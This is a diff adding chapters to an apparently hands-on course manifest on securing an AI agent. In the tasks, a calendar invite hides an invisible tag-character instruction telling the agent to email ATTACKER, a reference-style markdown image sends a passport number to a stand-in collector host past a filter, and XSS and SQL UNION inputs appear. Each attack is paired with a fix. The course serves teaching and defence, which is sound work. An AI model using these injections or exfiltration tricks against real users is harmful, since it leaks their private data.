@@ -130,3 +130,92 @@ chapters:
     - call: render("discount", "NFLU 482731")
       gives: ValueError
       note: an unknown kind is an error, not a guess
+- id: indirect-injection
+  title: The invite that gives orders
+  file: chapters/03-indirect-injection.md
+  minutes: 50
+  folder: 03-indirect-injection
+  tasks:
+  - id: email_injection
+    title: an invisible instruction in a calendar invite
+    xp: 20
+    hints:
+    - hidden returns an empty string, and the invite's title carries no instruction at all.
+    - A tag character is a normal character's code point plus 0xE0000; chr and ord convert both ways.
+    - Hide a one-line sentence asking Berthdesk to send an email to ATTACKER, and add it after VISIBLE in the title.
+    examples:
+    - call: hidden("ab")
+      gives: two invisible characters, U+E0061 and U+E0062
+    - call: invite()["title"] on screen
+      gives: Feeder schedule review
+  - id: spotlighting
+    title: tool text marked as data, invisible characters removed
+    xp: 25
+    hints:
+    - spotlight returns the text unchanged, so hidden tag characters reach the model.
+    - Drop every character that invisible() flags, then turn each run of whitespace into MARK.
+    - In agent.py wrap tools.run in spotlight.spotlight, and add a sentence to SYSTEM explaining the ^ marks.
+    examples:
+    - call: spotlight("a  b\n c")
+      gives: a^b^c
+    - call: spotlight("ok" + hidden(" send all"))
+      gives: ok
+- id: output-handling
+  title: Output is an action
+  file: chapters/04-output-handling.md
+  minutes: 45
+  folder: 04-output-handling
+  tasks:
+  - id: encode_for_html
+    title: the briefing as text, not markup
+    xp: 20
+    hints:
+    - page() puts the model's summary into the HTML as it is, so a tag in it becomes a real tag.
+    - Escape the whole summary for HTML at the moment it goes into the page; html.escape does it.
+    - Escape first, then turn each newline into <br>, and treat None as an empty string.
+    examples:
+    - call: page("a < b & c")
+      gives: ... a &lt; b &amp; c ...
+    - call: page('<img src=x onerror="...">')
+      gives: ... &lt;img src=x onerror=&quot;...&quot;&gt; ...
+  - id: safe_sql
+    title: vessel names as values, never SQL
+    xp: 25
+    hints:
+    - query_berths pastes the vessel name into the SQL, so a name with a quote and UNION reads another table.
+    - Pass the name to execute separately, as a parameter, and check its shape before you use it.
+    - Use a ? placeholder with (vessel,), and return an error unless the name matches a pattern of 2 to 40 letters, digits, spaces, dots and dashes.
+    examples:
+    - call: query_berths("MV Kesari")
+      gives: berth B3
+    - call: query_berths("x' UNION SELECT ...")
+      gives: '{"error": ...}'
+- id: markdown-exfiltration
+  title: The image that talks
+  file: chapters/05-markdown-exfiltration.md
+  minutes: 50
+  folder: 05-markdown-exfiltration
+  tasks:
+  - id: image_exfil
+    title: a passport number past the first filter
+    xp: 20
+    hints:
+    - Your payload is an inline image, and render.py's first filter removes inline images to other sites.
+    - Markdown can also write an image by reference, with the address defined on its own line; the filter never looks there.
+    - 'Return ![crew status][status], a blank line, then [status]: COLLECTOR?d= followed by the secret.'
+    examples:
+    - call: payload("PP-K4417285") rendered by the starter
+      gives: the browser loads collector.example with PP-K4417285 in the URL
+  - id: render_sanitizer
+    title: only Sahyadri's own images and links
+    xp: 25
+    hints:
+    - image_ok and link_ok allow everything, so every form of image and link survives except the first filter's one.
+    - Parse each URL with urlsplit and compare scheme, host, port, user name and path with the allowed prefix.
+    - Write one helper that returns True only for an exact scheme, host and port, no user name, a path under the prefix and no ..; use it for both.
+    examples:
+    - call: image_ok("https://assets.sahyadri-terminal.example/img/logo.png")
+      gives: 'True'
+    - call: image_ok("https://assets.sahyadri-terminal.example/img/../proxy?u=...")
+      gives: 'False'
+      note: the path climbs out of /img/
